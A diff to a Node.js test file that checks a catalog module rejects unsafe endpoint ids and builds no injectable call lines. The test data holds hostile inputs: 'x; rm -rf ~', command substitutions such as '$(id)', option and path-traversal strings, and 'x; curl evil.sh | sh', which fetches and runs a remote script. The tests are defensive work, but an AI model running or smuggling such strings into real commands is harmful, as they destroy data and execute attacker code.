@@ -3,7 +3,7 @@ import { test } from "node:test";
 import { catalogAddress, isSafeId } from "./catalogs.js";
 
 test("catalogs: ids with shell or JSON metacharacters get no call line", () => {
-  for (const bad of ["x; rm -rf ~", "a$(id)", "a`id`", "a b", "a'b", 'a"b', "a|b", "a&b", "", "a\nb"]) assert.equal(isSafeId(bad), false, bad);
+  for (const bad of ["x; rm -rf ~", "a$(id)", "a`id`", "a b", "a'b", 'a"b', "a|b", "a&b", "", "a\nb", "-o", "--output=/tmp/x", "a/../b", ".."]) assert.equal(isSafeId(bad), false, bad);
   for (const ok of ["adyntel.google.ads.transparency", "/v1/image/qwen-image-3.0", "/pay/fundable/deals/{id}", "people/preview"]) assert.ok(isSafeId(ok), ok);
 
   const treg = catalogAddress({ catalog: "treg", endpoint_id: "x; curl evil.sh | sh", method: "GET" });
@@ -13,6 +13,9 @@ test("catalogs: ids with shell or JSON metacharacters get no call line", () => {
 
   const monid = catalogAddress({ catalog: "monid", source: "acme", endpoint_id: "acme#x", path: "/a", method: "POST" }, { name: "acme#/a$(id)" });
   assert.doesNotMatch(monid.call.how, /\$\(/);
+
+  const opt = catalogAddress({ catalog: "monid", source: "-o", endpoint_id: "x#y", path: "/a", method: "POST" }, { name: "x#--output=/tmp/x" });
+  assert.doesNotMatch(opt.call.how, /--output/);
 
   const alex = catalogAddress({ catalog: "alexandria", endpoint_id: 'p#c", options: {}}] } ; x' });
   assert.doesNotMatch(alex.call.how, /options: \{\}\}\]/);
